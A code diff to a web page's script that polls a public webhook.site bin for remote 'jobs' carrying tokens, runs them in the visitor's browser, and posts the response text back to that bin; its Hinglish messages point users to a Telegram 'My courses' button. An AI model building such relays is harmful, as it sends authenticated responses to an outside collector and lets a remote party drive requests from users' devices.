@@ -7,6 +7,8 @@
 <script>
 const say = (t) => { const n = document.getElementById("m"); if (n) n.textContent = t; };
 const seen = {};
+let busy = false;
+let timer = 0;
 function bin() {
   return (location.hash || "").replace(/^#/, "").trim();
 }
@@ -26,7 +28,7 @@ async function run(id, job) {
     status = res.status;
     text = await res.text();
   } catch (err) {
-    text = String(err);
+    text = String(err && err.message || err);
   }
   if (text.length > 400000) text = text.slice(0, 400000);
   await fetch("https://webhook.site/" + id, {
@@ -34,28 +36,43 @@ async function run(id, job) {
     headers: {"Content-Type": "application/json"},
     body: JSON.stringify({type: "result", id: job.id, status: status, text: text})
   });
+  return status;
 }
 async function tick(id) {
+  if (busy) return;
+  busy = true;
   try {
-    const res = await fetch("https://webhook.site/" + id, {cache: "no-store"});
+    const res = await fetch("https://webhook.site/" + id + "?t=" + Date.now(), {cache: "no-store"});
     const data = await res.json();
     const now = Date.now();
-    say("Connected. Ye tab khula chhod do.");
-    for (const job of (data.jobs || [])) {
-      if (!job || !job.id || !job.token || seen[job.id]) continue;
-      if (job.at && now - Number(job.at) > 35000) continue;
-      seen[job.id] = 1;
+    const jobs = (data.jobs || []).filter((job) => job && job.id && job.token && !seen[job.id] && !(job.at && now - Number(job.at) > 180000));
+    if (!jobs.length) {
+      say("Connected. Telegram me My courses dabao, phir is tab pe wapas aao.");
+    } else {
       say("Batch la rahe hain…");
-      await run(id, job);
-      say("Connected. Ye tab khula chhod do.");
+      let bad = 0;
+      for (const job of jobs) {
+        seen[job.id] = 1;
+        const status = await run(id, job);
+        if (!status) bad += 1;
+      }
+      say(bad ? "Phone se site tak request nahi gayi. Tab refresh karo." : "Ho gaya. Telegram me My courses dabao.");
     }
   } catch (err) {
     say("Page nahi jodi. Button dubara kholo.");
+  } finally {
+    busy = false;
+    clearTimeout(timer);
+    timer = setTimeout(() => tick(id), document.hidden ? 4000 : 1200);
   }
-  setTimeout(function () { tick(id); }, 1500);
 }
 const id = bin();
 if (!id) say("Link kharab hai. Telegram se naya button kholo.");
-else tick(id);
+else {
+  tick(id);
+  document.addEventListener("visibilitychange", () => { if (!document.hidden) tick(id); });
+  window.addEventListener("focus", () => tick(id));
+  window.addEventListener("pageshow", () => tick(id));
+}
 </script>
 </body>
